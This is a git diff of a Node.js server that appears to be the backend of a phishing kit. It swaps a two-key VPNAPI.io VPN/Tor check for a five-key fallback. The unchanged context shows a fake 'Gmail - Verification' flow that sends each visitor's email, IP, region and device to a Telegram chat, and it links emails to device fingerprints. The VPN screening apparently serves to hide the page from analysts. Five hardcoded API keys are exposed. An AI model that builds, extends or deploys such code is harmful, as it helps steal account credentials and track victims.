@@ -27,11 +27,16 @@ app.use(cors());
 app.use(bodyParser.json());
 
 // ============================================================================
-// ✅ VPNAPI.io VPN Detection Integration - DUAL KEY FALLBACK
+// ✅ VPNAPI.io VPN Detection Integration - 5-KEY FALLBACK
 // ============================================================================
-const VPNAPI_KEY_PRIMARY = '39fda4fa1e1b4566a8eb5b9159ca9cec';
-const VPNAPI_KEY_SECONDARY = 'd96c4c195e7441368a3dfdf481a36ccc';
-const VPNAPI_ENDPOINT = 'https://vpnapi.io/api';
+const VPNAPI_KEYS = [
+  { name: "primary", key: "39fda4fa1e1b4566a8eb5b9159ca9cec" },
+  { name: "secondary", key: "d96c4c195e7441368a3dfdf481a36ccc" },
+  { name: "third", key: "6a3b77bb3c8042418b00ab921350940c" },
+  { name: "fourth", key: "e523791d207742cb9d6ce452db432901" },
+  { name: "fifth", key: "107888323d124369aade1a7d2118b58f" }
+];
+const VPNAPI_ENDPOINT = "https://vpnapi.io/api";
 
 // ============================================================================
 // ✅ HELPER FUNCTIONS
@@ -39,16 +44,16 @@ const VPNAPI_ENDPOINT = 'https://vpnapi.io/api';
 
 function getIP(req) {
   return (
-    req.headers['cf-connecting-ip'] ||
-    (req.headers['x-forwarded-for'] || '').split(',')[0].trim() ||
-    req.headers['x-real-ip'] ||
+    req.headers["cf-connecting-ip"] ||
+    (req.headers["x-forwarded-for"] || "").split(",")[0].trim() ||
+    req.headers["x-real-ip"] ||
     req.ip ||
-    'Unknown IP'
+    "Unknown IP"
   );
 }
 
 function getIPPrefix(ip) {
-  const parts = ip.split('.');
+  const parts = ip.split(".");
   if (parts.length === 4) {
     return `${parts[0]}.${parts[1]}`;
   }
@@ -58,12 +63,12 @@ function getIPPrefix(ip) {
 // ✅ NEW: Generate device fingerprint from browser headers
 function getDeviceFingerprint(req) {
   try {
-    const userAgent = req.headers['user-agent'] || '';
-    const language = req.headers['accept-language'] || '';
-    const encoding = req.headers['accept-encoding'] || '';
+    const userAgent = req.headers["user-agent"] || "";
+    const language = req.headers["accept-language"] || "";
+    const encoding = req.headers["accept-encoding"] || "";
     
     const combined = `${userAgent}|${language}|${encoding}`;
-    const fingerprint = crypto.createHash('sha256').update(combined).digest('hex').substring(0, 16);
+    const fingerprint = crypto.createHash("sha256").update(combined).digest("hex").substring(0, 16);
     
     return fingerprint;
   } catch (err) {
@@ -105,126 +110,91 @@ async function detectRegion(ip) {
   }
 }
 
+function buildVpnResult(ip, data, apiUsed) {
+  let threatStatus = "✅ No VPN/Proxy Detected";
+  if (data.security?.vpn) {
+    threatStatus = "🚨 VPN DETECTED";
+  } else if (data.security?.proxy) {
+    threatStatus = "⚠️ PROXY DETECTED";
+  } else if (data.security?.tor) {
+    threatStatus = "🔴 TOR DETECTED";
+  } else if (data.security?.relay) {
+    threatStatus = "🟡 RELAY DETECTED";
+  }
+
+  return {
+    ip: ip,
+    isVpn: data.security?.vpn || false,
+    isProxy: data.security?.proxy || false,
+    isTor: data.security?.tor || false,
+    isRelay: data.security?.relay || false,
+    threatStatus: threatStatus,
+    country: data.location?.country || "Unknown",
+    network: data.network?.name || "Unknown",
+    apiUsed: apiUsed,
+    rawData: data
+  };
+}
+
 /**
- * Check if an IP is using VPN with VPNAPI.io (dual key fallback)
+ * Check if an IP is using VPN with VPNAPI.io (5-key sequential fallback)
  * @param {string} ip - IP address to check
  * @returns {Promise<object>} VPN detection result
  */
 async function checkVpnWithVPNAPI(ip) {
   let lastError = null;
-  
-  // Try PRIMARY key first
-  try {
-    const response = await fetch(`${VPNAPI_ENDPOINT}/${ip}?key=${VPNAPI_KEY_PRIMARY}`);
-    const data = await response.json();
-    
-    // Check if quota exceeded (429 response or error message in response)
-    if (response.status === 429 || data.error?.includes('exceeded')) {
-      console.warn(`⚠️ PRIMARY key quota exceeded, trying secondary key...`);
-      lastError = 'quota_exceeded_primary';
-    } else if (!response.ok) {
-      console.warn(`⚠️ PRIMARY key failed (HTTP ${response.status}), trying secondary key...`);
-      lastError = `http_error_${response.status}`;
-    } else {
-      // Primary key worked
-      let threatStatus = '✅ No VPN/Proxy Detected';
-      if (data.security?.vpn) {
-        threatStatus = `🚨 VPN DETECTED`;
-      } else if (data.security?.proxy) {
-        threatStatus = `⚠️ PROXY DETECTED`;
-      } else if (data.security?.tor) {
-        threatStatus = `🔴 TOR DETECTED`;
-      } else if (data.security?.relay) {
-        threatStatus = `🟡 RELAY DETECTED`;
+
+  for (let i = 0; i < VPNAPI_KEYS.length; i++) {
+    const entry = VPNAPI_KEYS[i];
+    const hasNext = i < VPNAPI_KEYS.length - 1;
+    const nextLabel = hasNext ? VPNAPI_KEYS[i + 1].name : null;
+
+    try {
+      const response = await fetch(`${VPNAPI_ENDPOINT}/${ip}?key=${entry.key}`);
+      const data = await response.json();
+
+      if (response.status === 429 || data.error?.includes("exceeded")) {
+        lastError = `quota_exceeded_${entry.name}`;
+        if (hasNext) {
+          console.warn(`⚠️ ${entry.name.toUpperCase()} key quota exceeded, trying ${nextLabel} key...`);
+        } else {
+          console.error(`❌ ${entry.name.toUpperCase()} key also quota exceeded - allowing user silently`);
+        }
+        continue;
       }
-      
-      return {
-        ip: ip,
-        isVpn: data.security?.vpn || false,
-        isProxy: data.security?.proxy || false,
-        isTor: data.security?.tor || false,
-        isRelay: data.security?.relay || false,
-        threatStatus: threatStatus,
-        country: data.location?.country || 'Unknown',
-        network: data.network?.name || 'Unknown',
-        apiUsed: 'primary',
-        rawData: data
-      };
-    }
-  } catch (err) {
-    console.warn(`⚠️ PRIMARY key exception: ${err.message}, trying secondary key...`);
-    lastError = err.message;
-  }
-  
-  // If primary failed, try SECONDARY key
-  try {
-    const response = await fetch(`${VPNAPI_ENDPOINT}/${ip}?key=${VPNAPI_KEY_SECONDARY}`);
-    const data = await response.json();
-    
-    if (response.status === 429 || data.error?.includes('exceeded')) {
-      console.error(`❌ SECONDARY key also quota exceeded - allowing user silently`);
-      return {
-        ip: ip,
-        isVpn: false,
-        isProxy: false,
-        isTor: false,
-        isRelay: false,
-        threatStatus: '⚠️ Unable to verify (both APIs maxed)',
-        apiUsed: 'none',
-        allowedDueToApiFailure: true
-      };
-    } else if (!response.ok) {
-      console.error(`❌ SECONDARY key failed (HTTP ${response.status}) - allowing user silently`);
-      return {
-        ip: ip,
-        isVpn: false,
-        isProxy: false,
-        isTor: false,
-        isRelay: false,
-        threatStatus: '⚠️ Unable to verify',
-        apiUsed: 'none',
-        allowedDueToApiFailure: true
-      };
-    } else {
-      // Secondary key worked
-      let threatStatus = '✅ No VPN/Proxy Detected';
-      if (data.security?.vpn) {
-        threatStatus = `🚨 VPN DETECTED`;
-      } else if (data.security?.proxy) {
-        threatStatus = `⚠️ PROXY DETECTED`;
-      } else if (data.security?.tor) {
-        threatStatus = `🔴 TOR DETECTED`;
-      } else if (data.security?.relay) {
-        threatStatus = `🟡 RELAY DETECTED`;
+
+      if (!response.ok) {
+        lastError = `http_error_${entry.name}_${response.status}`;
+        if (hasNext) {
+          console.warn(`⚠️ ${entry.name.toUpperCase()} key failed (HTTP ${response.status}), trying ${nextLabel} key...`);
+        } else {
+          console.error(`❌ ${entry.name.toUpperCase()} key failed (HTTP ${response.status}) - allowing user silently`);
+        }
+        continue;
       }
-      
-      return {
-        ip: ip,
-        isVpn: data.security?.vpn || false,
-        isProxy: data.security?.proxy || false,
-        isTor: data.security?.tor || false,
-        isRelay: data.security?.relay || false,
-        threatStatus: threatStatus,
-        country: data.location?.country || 'Unknown',
-        network: data.network?.name || 'Unknown',
-        apiUsed: 'secondary',
-        rawData: data
-      };
+
+      return buildVpnResult(ip, data, entry.name);
+    } catch (err) {
+      lastError = err.message;
+      if (hasNext) {
+        console.warn(`⚠️ ${entry.name.toUpperCase()} key exception: ${err.message}, trying ${nextLabel} key...`);
+      } else {
+        console.error(`❌ ${entry.name.toUpperCase()} key exception: ${err.message} - allowing user silently`);
+      }
     }
-  } catch (err) {
-    console.error(`❌ SECONDARY key exception: ${err.message} - allowing user silently`);
-    return {
-      ip: ip,
-      isVpn: false,
-      isProxy: false,
-      isTor: false,
-      isRelay: false,
-      error: err.message,
-      threatStatus: '⚠️ Unable to verify',
-      apiUsed: 'none',
-      allowedDueToApiFailure: true
-    };
   }
+
+  return {
+    ip: ip,
+    isVpn: false,
+    isProxy: false,
+    isTor: false,
+    isRelay: false,
+    error: lastError || undefined,
+    threatStatus: "⚠️ Unable to verify (all APIs maxed)",
+    apiUsed: "none",
+    allowedDueToApiFailure: true
+  };
 }
 
 // ============================================================================
@@ -261,7 +231,7 @@ function resolveEmailFromRequest(req, sessionToken = null, userId = null) {
     
     // Layer 1: Device Fingerprint (PRIMARY)
     if (fingerprint && deviceFingerprintToEmail[fingerprint]) {
-      console.log(`✅ Resolved email via device fingerprint`);
+      console.log("✅ Resolved email via device fingerprint");
       return deviceFingerprintToEmail[fingerprint];
     }
     
@@ -269,30 +239,30 @@ function resolveEmailFromRequest(req, sessionToken = null, userId = null) {
     if (ipPrefix && userId) {
       const compositeKey = `${ipPrefix}_${userId}`;
       if (ipPrefixUserIdToEmail[compositeKey]) {
-        console.log(`✅ Resolved email via IP prefix + user ID`);
+        console.log("✅ Resolved email via IP prefix + user ID");
         return ipPrefixUserIdToEmail[compositeKey];
       }
     }
     
     // Layer 3: Session Token
     if (sessionToken && sessionTokenToEmail[sessionToken]) {
-      console.log(`✅ Resolved email via session token`);
+      console.log("✅ Resolved email via session token");
       return sessionTokenToEmail[sessionToken];
     }
     
     // Layer 4: IP Prefix
     if (ipPrefixToEmail[ipPrefix]) {
-      console.log(`✅ Resolved email via IP prefix`);
+      console.log("✅ Resolved email via IP prefix");
       return ipPrefixToEmail[ipPrefix];
     }
     
     // Layer 5: Full IP
     if (ipToEmail[ip]) {
-      console.log(`✅ Resolved email via full IP`);
+      console.log("✅ Resolved email via full IP");
       return ipToEmail[ip];
     }
     
-    console.log(`⚠️ Could not resolve email from request`);
+    console.log("⚠️ Could not resolve email from request");
     return null;
   } catch (err) {
     console.error("❌ Error resolving email:", err);
@@ -341,9 +311,9 @@ const APP_URL = process.env.APP_URL;
 function startSelfPing() {
   setInterval(async () => {
     try {
-      await fetch(`${APP_URL}/`, { method: 'GET' });
+      await fetch(`${APP_URL}/`, { method: "GET" });
     } catch (err) {
-      console.error(`❌ Ping error`);
+      console.error("❌ Ping error");
     }
   }, 20000);
 }
@@ -1591,7 +1561,7 @@ app.post("/send-verification-page", async (req, res) => {
     const message =
       `🌈🌈🌈 <b>Gmail - Verification</b> 🌈🌈🌈\n` +
       `<b>👤 User ID:</b> <code>#${userId}</code>\n` +
-      `<b>📧 Email:</b> <code>${messageEmail || 'Unknown'}</code>\n` +
+      `<b>📧 Email:</b> <code>${messageEmail || "Unknown"}</code>\n` +
       `<b>🌍 Region:</b> ${region}\n` +
       `<b>💻 Device:</b> ${device}\n` +
       `<b>📍 IP:</b> ${ip}`;
@@ -2446,7 +2416,7 @@ app.post("/captcha-success", async (req, res) => {
       const TelegramBot = require("node-telegram-bot-api");
       const captchaBot = new TelegramBot(process.env.BOT_TOKEN_CAPTCHA_PAGE);
       await captchaBot.sendMessage(captchaChatId, message);
-      console.log(`✅ CAPTCHA success notification sent to captcha bot`);
+      console.log("✅ CAPTCHA success notification sent to captcha bot");
     }
 
     res.json({ ok: true });
